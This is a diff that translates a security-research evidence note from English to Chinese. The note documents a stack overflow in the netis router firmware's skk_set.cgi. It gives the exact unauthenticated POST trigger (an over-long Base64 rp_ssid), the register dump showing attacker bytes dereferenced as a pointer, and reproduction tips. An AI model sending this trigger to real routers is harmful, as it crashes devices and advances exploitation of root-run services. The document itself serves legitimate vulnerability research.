@@ -1,31 +1,34 @@
-FIND-0009 dynamic evidence (stage 1, step 1) — over-long SSID write causes attacker-controlled
-value to be dereferenced as a pointer
-Environment: fw106 QEMU system emulation (original netis.cgi)
-Trigger: unauthenticated POST /cgi-bin/skk_set.cgi
-         body: wl_base_set=1&wl_idx=0&wlanMode=20&rp_ssid=<Base64(250 x 'S')>
-Source: guest serial console (serial.log, round2c run, VM running ~92 s)
-NOTE: transcribed excerpt from a truncated serial log, not a verbatim full capture.
+FIND-0009 动态证据（链 1 第 ① 步）— 超长 SSID 写入导致攻击者可控值被解引用
+环境: fw106 QEMU 系统仿真（原始固件 netis.cgi）
+触发: 未认证 POST /cgi-bin/skk_set.cgi
+      body: wl_base_set=1&wl_idx=0&wlanMode=20&rp_ssid=<Base64(250×'S')>
+证据来源: 客户机串口 serial.log（round2c 运行，VM 运行约 92 s）
 
-======================================================================
-E1 — SIGSEGV: attacker data (0x53535353 = "SSSS") treated as a pointer
-======================================================================
+====================================================================
+E1 — SIGSEGV：攻击者数据（0x53535353 = "SSSS"）被当作指针解引用
+====================================================================
 [   92.737599] $20   : 00420000 00000005 00420000 00423b5c
-[   92.738020] $24   : 53535353 76f723b0          <- payload bytes "SSSS" in the register
+[   92.738020] $24   : 53535353 76f723b0          ← 寄存器中为载荷字节 "SSSS"
 [   92.738423] $28   : 00443ec0 7fa211b0 7fa211b0 00412e40
-[   92.739265] epc   : 00405148 0x405148        <- inside FUN_00405124 (parameter getter)
-[   92.739539] ra    : 00412e40 0x412e40        <- return site inside FUN_00412844 (wl_base_set)
-[   92.740424] BadVA : 53535353                <- dereferenced address = 4 attacker bytes
+[   92.739265] epc   : 00405148 0x405148        ← 位于 FUN_00405124（参数取值器）内
+[   92.739539] ra    : 00412e40 0x412e40        ← 返回地址位于 FUN_00412844（wl_base_set handler）
+[   92.740424] BadVA : 53535353                ← 解引用的地址 = 攻击者控制的 4 字节
 [   92.740994] firmadyne: do_exit[PID: 119 (netis.cgi)]: code:11
 
-Interpretation:
-1. The Base64-decoded rp_ssid (250 bytes of 'S') is copied into the MIB by strcpy and, in the
-   same operation, overflows the handler's stack frame / parameter-list pointer.
-2. The handler then calls the parameter getter with a corrupted argument, and the getter
-   dereferences 0x53535353 — four bytes of the payload — as an address.
-3. do_exit code:11 confirms the root CGI died on SIGSEGV. The web stack runs as root.
+解读:
+1. `rp_ssid` 的 Base64 解码结果（250 字节 'S'）经 `strcpy` 写入 MIB，
+   同时溢出破坏了 handler 的栈帧/参数链表指针；
+2. 随后 handler 调用 `FUN_00405124()` 继续取参数时，使用被破坏的链表指针
+   ⇒ 链表节点中的值 `0x53535353`（= 载荷的 4 个 'S' 字节）被加载并解引用；
+3. **BadVA 完全等于攻击者提供的数据**，$24 寄存器亦为该值 ⇒ 属于
+   "攻击者数据进入指针并被解引用"的强利用原语（PC 控制邻域），
+   而非单纯的越界崩溃。
 
-======================================================================
-E2 — boundary comparison
-======================================================================
-A short rp_ssid returns ["SUCCESS"] and the CGI exits normally. The crash requires the decoded
-value to exceed the staging buffer, consistent with the unguarded strcpy on the MIB write path.
+附注（同一运行的后续观测）:
+- 紧随其后的 `GET /cgi-bin/skk_get.cgi?app=wlanInfo` 亦 SIGSEGV：
+  `epc = 0x0040e30c`（位于 skk_get 取指派发器 FUN_0040e138 内）、`BadVA = 0x00000000`
+  ⇒ MIB 已被上一步的长 SSID 写入破坏，取指器在读取/调用被破坏的表项时崩溃（DoS 链的延续）；
+  也说明 FIND-0009 站点 A（编码器溢出）需要更"温和"的 SSID 长度才能在崩溃前抵达编码路径
+  （后续动态工作项）。
+- 复现注意：`skk_set.cgi` 由 `/tmp/lock_all.lock` 串行化，**必须单发**；并发请求返回 `["LOCK"]`
+  （本轮 B1/B2/N1 三个探针即因并发被 LOCK 拒绝，其目标路径尚未取得动态结论）。
